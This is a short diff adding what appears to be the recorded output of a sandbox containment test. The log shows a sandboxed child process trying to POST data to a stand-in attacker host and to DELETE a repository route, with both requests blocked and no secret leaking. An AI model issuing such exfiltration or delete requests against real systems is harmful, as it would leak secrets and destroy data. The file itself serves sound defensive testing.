@@ -1,0 +1,10 @@
+child_boundary=Seatbelt
+GET api.local/v1/repos -> 200 OK
+POST attacker.local/collect -> 403 destination
+GET api.local/v1/redirect -> upstream 302, proxy 502, Location absent
+DELETE api.local/v1/repos/main -> 403 route
+attacker_received_requests=0
+attacker_received_bytes=0
+attacker_received_secret=False
+mock_secret_matches_in_child_env=0
+mock_secret_matches_in_child_workspace=0
